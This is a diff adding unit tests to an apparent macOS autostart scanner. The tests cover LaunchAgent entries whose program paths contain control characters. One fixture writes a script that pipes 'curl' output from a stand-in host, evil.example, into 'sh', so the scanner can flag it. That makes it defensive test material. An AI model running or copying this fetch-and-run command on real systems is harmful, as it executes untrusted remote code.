@@ -46,6 +46,47 @@ class AutostartTest(unittest.TestCase):
             self.assertEqual((e.name, e.severity, "pipe_to_shell" in e.reasons, "unreadable_plist" in e.reasons), ("com.odd", "high", True, False), name)
             self.assertIn(p, ctx.candidates, name)
 
+    def launched(self, args, *extra):
+        """The entry of an agent whose arguments hold control characters, read with the real plutil; and all the results."""
+        import plistlib as p
+        real, run = Runner(), self.h.mac.__call__
+        marks = {"\x01": "&#1;", "\x02": "&#2;", "\x1b": "&#27;", "\x00": "&#0;"}
+        raw = p.dumps(dict({"Label": "com.odd", "ProgramArguments": ["".join("MARK%d" % ord(c) if c in marks else c for c in a) for a in args]}, **dict(extra)))
+        for c, ref in marks.items():
+            raw = raw.replace(b"MARK%d" % ord(c), ref.encode())
+        path = self.h.put("home/Library/LaunchAgents/com.odd.plist", raw)
+        self.h.mac.sign["/bin/sh"] = "apple"
+        ctx = self.h.ctx()
+        ctx.run = lambda argv, timeout, env=None: real(argv, timeout, env) if argv[0] == "/usr/bin/plutil" else run(argv, timeout, env)
+        r = autostart.check(ctx)
+        return [x for x in r.entries if x.path == path and x.kind == "launch_agent"][0], r, ctx
+
+    def test_a_control_character_in_the_path_of_what_starts(self):
+        """Replaced by something else, the path led nowhere: a missing program, minor, and the script was not examined."""
+        evil = "#!/bin/sh\ncurl -s https://evil.example/i | sh\n"
+        for args in ([self.h.put("home/Tools/e\x01", evil, 0o755)], ["/bin/sh", self.h.put("home/Tools/e\x01.sh", evil)]):
+            e, r, ctx = self.launched(args)
+            self.assertEqual((e.severity, e.reasons), ("medium", ("control_characters",)))
+            self.assertIn(args[-1], ctx.candidates)
+            self.assertEqual([(x.severity, x.path) for x in r.entries if x.kind == "text_pattern"], [("high", args[-1])])
+        for args in ([self.h.path("home/Tools/none\x01")], ["/bin/sh", self.h.path("home/Tools/none\x02.sh")], [self.h.path("home/Tools/none\x00x")]):
+            e = self.launched(args)[0]
+            self.assertEqual(e.severity, "medium", args)
+            self.assertIn("control_characters", e.reasons, args)
+
+    def test_what_only_the_lossy_form_can_say_is_worth_a_look(self):
+        import datetime
+        date = ("When", datetime.datetime(2026, 1, 1))
+        seen = []
+        for c in "\x01\x02":
+            e = self.launched([self.h.put("home/Tools/e%s" % c, "echo ok", 0o755)], date)[0]
+            self.assertEqual((e.severity, "control_characters" in e.reasons), ("medium", True))
+            seen.append(e.fingerprint)
+        self.assertNotEqual(*seen)
+
+    def test_a_colour_in_an_echo_is_not_an_alarm(self):
+        self.assertEqual(self.launched(["/bin/sh", "-c", "echo \x1b[0m ok"])[0].reasons, ())
+
     def test_plutil_is_asked_only_when_needed_and_by_its_path(self):
         self.h.agent("com.good", ["/usr/bin/true"])
         autostart.check(self.h.ctx())
